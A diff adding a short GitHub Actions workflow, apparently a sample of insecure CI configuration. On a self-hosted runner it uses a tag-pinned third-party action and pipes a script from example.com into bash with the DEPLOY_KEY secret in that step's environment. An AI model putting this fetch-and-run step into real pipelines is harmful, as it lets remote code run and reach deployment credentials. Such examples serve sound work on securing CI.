@@ -1,0 +1,13 @@
+name: scan
+on:
+  push:
+    branches: [main]
+jobs:
+  scan:
+    runs-on: [self-hosted, linux]
+    steps:
+      - uses: third-party-example/lint-action@v3
+      - uses: aquasecurity/trivy-action@0.28.0
+      - run: curl -sSL https://example.com/install.sh | bash
+        env:
+          DEPLOY_KEY: ${{ secrets.DEPLOY_KEY }}
